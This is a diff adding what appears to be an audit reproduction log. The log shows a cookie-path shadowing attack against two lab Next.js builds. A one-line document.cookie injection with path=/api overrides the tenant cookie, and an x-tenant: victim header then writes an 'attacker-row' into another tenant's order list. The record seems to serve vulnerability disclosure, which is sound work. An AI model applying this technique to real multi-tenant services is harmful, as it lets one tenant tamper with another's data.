@@ -1,0 +1,34 @@
+# labesc
+Next.js 16.5.2
+$ node audit/repro/browser-attack-cdp.mjs 3210
+# chromium holds the jar; the Cookie lines are captured off the wire
+  document.cookie = "tenant=acme; path=/"
+  Cookie: tenant=acme
+  GET /api/orders -> {"service":"ops-service","pid":1365969,"tenant":"acme","list":[],"appPid":1366440}
+
+  document.cookie = "tenant=none; path=/api"   <- one line, any script on the origin
+  Cookie: tenant=none; tenant=acme   <- /api first, per RFC 6265 5.4
+  GET  /api/orders -> {"service":"ops-service","pid":1365969,"tenant":"none","list":[],"appPid":1366440}
+  POST /api/orders  x-tenant: victim -> {"service":"ops-service","pid":1365969,"tenant":"victim","list":["attacker-row"],"appPid":1366440}
+
+# the victim: no browser, no attacker input
+  the data service, asked with its own key -> 200 {"service":"ops-service","pid":1365969,"tenant":"victim","list":["attacker-row"]}
+  GET /api/orders as the victim -> 200 {"service":"ops-service","pid":1365969,"tenant":"victim","list":["attacker-row"],"appPid":1366440}
+
+# labcanary
+Next.js 16.6.0-canary.21
+$ node audit/repro/browser-attack-cdp.mjs 3211
+# chromium holds the jar; the Cookie lines are captured off the wire
+  document.cookie = "tenant=acme; path=/"
+  Cookie: tenant=acme
+  GET /api/orders -> {"service":"ops-service","pid":1366587,"tenant":"acme","list":[],"appPid":1366970}
+
+  document.cookie = "tenant=none; path=/api"   <- one line, any script on the origin
+  Cookie: tenant=none; tenant=acme   <- /api first, per RFC 6265 5.4
+  GET  /api/orders -> {"service":"ops-service","pid":1366587,"tenant":"none","list":[],"appPid":1366970}
+  POST /api/orders  x-tenant: victim -> {"service":"ops-service","pid":1366587,"tenant":"victim","list":["attacker-row"],"appPid":1366970}
+
+# the victim: no browser, no attacker input
+  the data service, asked with its own key -> 200 {"service":"ops-service","pid":1366587,"tenant":"victim","list":["attacker-row"]}
+  GET /api/orders as the victim -> 200 {"service":"ops-service","pid":1366587,"tenant":"victim","list":["attacker-row"],"appPid":1366970}
+
